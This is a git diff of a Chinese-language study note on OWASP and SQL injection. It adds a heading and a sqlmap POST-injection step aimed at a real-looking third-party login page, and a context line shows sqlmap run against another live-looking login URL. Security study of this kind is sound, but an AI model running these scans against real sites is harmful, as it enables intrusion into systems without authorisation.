@@ -3,7 +3,7 @@
 OWASP 的全名為開放式 web 應用安全專案（Open Web Application Security Project）
 
 
-1 .SQL Injection
+## 1 .SQL Injection
 
 範例 [#](https://ithelp.ithome.com.tw/articles/10185402)
 ```
@@ -28,9 +28,18 @@ python sqlmap.py -u "https://ies5-rc.teammodel.net/login/student"  --batch --ban
 
 
 
-## 入門
+### 入門
+[Sqlmap POST注入 三种方法](https://www.cnblogs.com/changpuyi/p/12952779.html)
 
-https://blog.csdn.net/qq_44720671/article/details/89080240
+* 1、判断是否有post注入？
+```
+
+root@Kali：~# sqlmap -u http://vip.fj0730.cn/login.asp --forms
+```
+順利的話，可以得到哪種資料庫
+
+比如数据库是：Microsoft SQL Server，也就是mssql；
+
 
 ### 1 检测注入点是否可用
 ```
@@ -43,6 +52,8 @@ https://blog.csdn.net/qq_44720671/article/details/89080240
 ```
 id: "123", pw: "444"
 ```
+
+
 
 
 ***
